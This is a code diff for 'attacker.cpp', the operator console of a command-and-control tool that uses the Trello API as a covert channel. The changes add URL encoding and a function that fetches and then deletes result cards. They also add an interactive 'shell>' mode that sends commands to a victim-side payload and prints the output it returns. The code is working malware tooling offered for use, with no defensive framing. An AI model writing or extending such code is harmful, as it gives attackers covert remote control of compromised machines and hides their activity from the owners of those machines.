@@ -1,9 +1,14 @@
-// attacker.cpp
+// attacker.cpp (interactive version)
 // Compile: cl /EHsc attacker.cpp /link winhttp.lib
+
 #include "http_utils.h"
 #include <iostream>
 #include <thread>
 #include <chrono>
+#include <algorithm>
+#include <sstream>
+#include <iomanip>
+#include <cctype>
 
 // --- Configuration (embed these in your payload) ---
 
@@ -18,7 +23,25 @@ const std::string COMMANDS_LIST_ID = "6a6ca4a36f0fdda9c3e26595";
 // RESULTS_LIST_ID: this is the ID of the list where you will fetch results
 const std::string RESULTS_LIST_ID  = "6a6cb0d238443b157e6481cc";
 
-// Convert JSON escape sequences back to real characters
+
+// Simple URL encoding for special characters
+std::string url_encode(const std::string& value) {
+    std::ostringstream escaped;
+    escaped.fill('0');
+    escaped << std::hex;
+    for (char c : value) {
+        if (isalnum((unsigned char)c) || c == '-' || c == '_' || c == '.' || c == '~') {
+            escaped << c;
+        } else if (c == ' ') {
+            escaped << '+';
+        } else {
+            escaped << '%' << std::uppercase << std::setw(2) << int((unsigned char)c);
+        }
+    }
+    return escaped.str();
+}
+
+// JSON unescaping (same as before)
 std::string UnescapeJson(const std::string& s) {
     std::string out;
     out.reserve(s.size());
@@ -30,8 +53,7 @@ std::string UnescapeJson(const std::string& s) {
                 case 't':  out += '\t'; ++i; break;
                 case '\\': out += '\\'; ++i; break;
                 case '"':  out += '\"'; ++i; break;
-                // Add other escapes (b, f, /) if you ever need them
-                default:   out += s[i];       // keep the backslash if unknown
+                default:   out += s[i];
             }
         } else {
             out += s[i];
@@ -49,20 +71,44 @@ std::wstring BuildPath(const std::string& endpoint) {
     return std::wstring(full.begin(), full.end());
 }
 
-// Post a command to the Trello list for execution.
-// trello.com/1/cards?key=<API_KEY>&token=<TOKEN>&idList=<COMMANDS_LIST_ID>&name=<command>
+// Post a command card (now uses proper URL encoding)
 void PostCommand(const std::string& command) {
     std::string fullQuery = "?key=" + API_KEY + "&token=" + TOKEN +
                             "&idList=" + COMMANDS_LIST_ID +
-                            "&name=" + command;
+                            "&name=" + url_encode(command);
     std::wstring wPath = std::wstring(L"/1/cards") + std::wstring(fullQuery.begin(), fullQuery.end());
     HttpPost(L"api.trello.com", wPath.c_str(), "");
     std::cout << "[+] Command posted.\n";
 }
 
-// Fetch results from the Trello list and display them, then delete the result cards.
-// trello.com/1/lists/<RESULTS_LIST_ID>/cards?filter=open
-void FetchResults() {
+// [NEW] Fetch and delete a single result card (the oldest open one)
+// Returns true if a result was found, and fills 'command' and 'output'.
+bool FetchSingleResult(std::string& command, std::string& output) {
+    std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
+    std::wstring wListPath = BuildPath(listPath);
+    std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+    if (cardsJson.empty()) return false;
+
+    std::vector<std::string> cardIds   = JsonExtractArrayStrings(cardsJson, "id");
+    std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
+    std::vector<std::string> cardDescs = JsonExtractArrayStrings(cardsJson, "desc");
+
+    if (cardIds.empty()) return false;
+
+    // Use the first (oldest) card
+    command = UnescapeJson(cardNames[0]);
+    output  = UnescapeJson(cardDescs[0]);
+
+    // Delete it immediately
+    std::string deletePath = "/1/cards/" + cardIds[0];
+    std::wstring wDeletePath = BuildPath(deletePath);
+    HttpDelete(L"api.trello.com", wDeletePath.c_str());
+
+    return true;
+}
+
+// Original FetchResults can be kept for the manual 'results' command
+void FetchAllResults() {
     std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
     std::wstring wListPath = BuildPath(listPath);
     std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
@@ -94,19 +140,64 @@ void FetchResults() {
 }
 
 int main() {
-    std::cout << "Trello C2 Attacker Console\n";
-    std::cout << "Commands: 'cmd <command>' to execute, 'results' to fetch output, 'quit' to exit\n";
+    std::cout << "Trello C2 Attacker Console (Interactive mode enabled)\n";
+    std::cout << "Commands:\n"
+              << "  cmd <command>    - one-shot (outside session)\n"
+              << "  interact         - start an interactive terminal session\n"
+              << "  results          - fetch all results (for one-shot)\n"
+              << "  quit             - exit\n\n";
+
     std::string input;
     while (true) {
         std::cout << ">> ";
         std::getline(std::cin, input);
         if (input == "quit") break;
+
         if (input.rfind("cmd ", 0) == 0) {
             std::string command = input.substr(4);
             PostCommand(command);
-        } else if (input == "results") {
-            FetchResults();
-        } else {
+        }
+        else if (input == "results") {
+            FetchAllResults();
+        }
+        else if (input == "interact") {
+            std::cout << "[*] Starting interactive session...\n";
+            PostCommand("!session_start");
+            std::this_thread::sleep_for(std::chrono::seconds(10));
+
+            // Delete any pending results (including the session start feedback)
+            FetchAllResults();
+
+            std::string userCmd;
+            std::cout << "[*] Interactive shell. Type 'exit' to quit.\n";
+            while (true) {
+                std::cout << "shell> ";
+                std::getline(std::cin, userCmd);
+                if (userCmd == "exit") break;
+
+                PostCommand(userCmd);
+
+                std::string cmd, out;
+                bool gotResult = false;
+                for (int attempt = 0; attempt < 30 && !gotResult; ++attempt) {
+                    if (FetchSingleResult(cmd, out)) {
+                        std::cout << out;
+                        if (!out.empty() && out.back() != '\n') std::cout << std::endl;
+                        gotResult = true;
+                    } else {
+                        std::this_thread::sleep_for(std::chrono::seconds(1));
+                    }
+                }
+                if (!gotResult)
+                    std::cout << "[!] No response within 30 seconds.\n";
+            }
+
+            std::cout << "[*] Stopping session...\n";
+            PostCommand("!session_stop");
+            std::this_thread::sleep_for(std::chrono::seconds(3));
+            FetchAllResults();   // optional clean‑up
+        }
+        else {
             std::cout << "Unknown command.\n";
         }
     }
